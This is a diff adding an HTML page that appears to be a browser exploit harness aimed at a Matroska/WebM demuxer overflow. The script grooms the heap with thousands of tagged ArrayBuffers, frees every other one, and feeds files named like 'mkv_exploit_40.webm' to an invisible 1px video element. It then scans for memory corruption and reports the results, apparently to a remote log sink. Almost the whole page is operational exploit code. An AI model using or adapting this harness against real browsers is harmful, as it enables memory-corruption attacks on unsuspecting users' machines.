@@ -1,0 +1,169 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width,initial-scale=1">
+<title>MKV probe // 14.04</title>
+<style>
+  html,body{margin:0;background:#0a0a0a;color:#c0ffc0;font:12px/1.45 monospace;padding:8px}
+  #log{white-space:pre-wrap;word-break:break-all}
+  .err{color:#ff6b5e}.ok{color:#58d68d}.inf{color:#9a85b8}
+  video{width:1px;height:1px;opacity:0;position:absolute;left:-10px;top:-10px}
+</style>
+</head>
+<body>
+<div id="log"></div>
+<textarea id="logdump" readonly style="display:none"></textarea>
+
+<!-- The pipe captures console.log and ships it to the sink, so this probe
+     reports itself: no screenshot, no manual upload. It also replays the
+     journal of a renderer that died, which is exactly what a demuxer
+     overflow is likely to do. -->
+<script src="logpipe2.js"></script>
+<script>
+(function () {
+  "use strict";
+  var logEl = document.getElementById("log");
+
+  function say(tag, msg, cls) {
+    var line = "[" + tag + "] " + msg;
+    console.log(line);
+    try {
+      var d = document.createElement("div");
+      d.className = cls || "";
+      d.textContent = line;
+      logEl.appendChild(d);
+    } catch (e) {}
+  }
+
+  var q = null;
+  try { q = new URLSearchParams(location.search); } catch (e) {}
+  function num(name, dflt) {
+    var v = q ? parseInt(q.get(name), 10) : NaN;
+    return v > 0 ? v : dflt;
+  }
+
+  var HOLE = num("hole", 64);
+  var SPRAY = num("spray", 20000);
+  var VARIANTS = [
+    "exploit.webm",
+    "mkv_exploit_40.webm",
+    "mkv_exploit_80.webm",
+    "mkv_exploit_16.webm",
+    "mkv_exploit_neg.webm",
+  ];
+  var only = q && q.get("var");
+  if (only) VARIANTS = [only];
+
+  say("MKV-PROBE", "start spray=" + SPRAY + " hole=" + HOLE +
+    " variants=" + VARIANTS.length, "inf");
+
+  // ---- heap shaping -------------------------------------------------------
+  // Tagged ArrayBuffers of the same size class as the truncated allocation,
+  // every other one released, so the parser's malloc has holes to land in and
+  // neighbours to overflow into.
+  var spray = new Array(SPRAY);
+  for (var i = 0; i < SPRAY; i++) {
+    var ab = new ArrayBuffer(HOLE);
+    var dv = new DataView(ab);
+    dv.setUint32(0, 0xcafe0000 | (i & 0xffff), true);
+    dv.setFloat64(8, i, true);
+    spray[i] = { ab: ab, dv: dv };
+  }
+  var freedCount = 0;
+  for (var j = 1; j < SPRAY; j += 2) { spray[j] = null; freedCount++; }
+  try {
+    var pressure = [];
+    for (var p = 0; p < 800; p++) pressure.push(new ArrayBuffer(0x1000));
+    pressure.length = 0;
+  } catch (e) {}
+  say("MKV-PROBE", "shaped: freed=" + freedCount + " kept=" + (SPRAY - freedCount), "ok");
+
+  // ---- scan ---------------------------------------------------------------
+  var everCorrupt = 0;
+  var everExpanded = 0;
+
+  function scan(variant) {
+    var corrupt = 0;
+    var expanded = 0;
+    var firstIdx = -1;
+    var firstGot = 0;
+    for (var i = 0; i < spray.length; i += 2) {
+      var s = spray[i];
+      if (!s) continue;
+      // 0xcafe0000 | idx is a negative int32; getUint32 returns unsigned, so
+      // the expected side has to be normalised or every buffer looks corrupt.
+      var expected = (0xcafe0000 | (i & 0xffff)) >>> 0;
+      try {
+        if (s.ab.byteLength !== HOLE) {
+          expanded++;
+          if (firstIdx < 0) { firstIdx = i; firstGot = -2; }
+          continue;
+        }
+        var got = s.dv.getUint32(0, true) >>> 0;
+        if (got !== expected) {
+          corrupt++;
+          if (firstIdx < 0) { firstIdx = i; firstGot = got >>> 0; }
+        }
+      } catch (e) {
+        corrupt++;
+        if (firstIdx < 0) { firstIdx = i; firstGot = -1; }
+      }
+    }
+    everCorrupt += corrupt;
+    everExpanded += expanded;
+    say(
+      "MKV-SCAN",
+      "var=" + variant + "-clean=" + (SPRAY / 2 - corrupt - expanded) +
+        "-corrupt=" + corrupt + "-expanded=" + expanded +
+        "-first=" + firstIdx + "-got=0x" + (firstGot >>> 0).toString(16),
+      corrupt + expanded > 0 ? "ok" : "inf",
+    );
+    return corrupt + expanded;
+  }
+
+  // ---- demuxer ------------------------------------------------------------
+  // One variant at a time. An error event is expected: the poisoned
+  // CodecPrivate is meant to break the parse *after* the overflow.
+  var index = 0;
+
+  function next() {
+    if (index >= VARIANTS.length) {
+      say("MKV-SUMMARY",
+        "corrupt=" + everCorrupt + "-expanded=" + everExpanded +
+        "-verdict=" + (everExpanded ? "length-expanded" :
+          everCorrupt ? "data-corruption" : "no-corruption"),
+        everCorrupt + everExpanded ? "ok" : "err");
+      return;
+    }
+    var variant = VARIANTS[index++];
+    say("MKV-LOAD", variant, "inf");
+    var video = document.createElement("video");
+    video.muted = true;
+    video.preload = "auto";
+    video.autoplay = false;
+    var done = false;
+    function finish(why) {
+      if (done) return;
+      done = true;
+      say("MKV-EVENT", variant + "-" + why, "inf");
+      try { video.removeAttribute("src"); video.load(); video.remove(); } catch (e) {}
+      scan(variant);
+      setTimeout(next, 400);
+    }
+    video.addEventListener("loadedmetadata", function () { finish("loadedmetadata"); });
+    video.addEventListener("canplay", function () { finish("canplay"); });
+    video.addEventListener("error", function () {
+      var e = video.error;
+      finish("error:" + (e ? e.code : "?"));
+    });
+    document.body.appendChild(video);
+    setTimeout(function () { finish("timeout"); }, 7000);
+    try { video.src = variant; } catch (e) { finish("src-threw"); }
+  }
+
+  setTimeout(next, 300);
+})();
+</script>
+</body>
+</html>
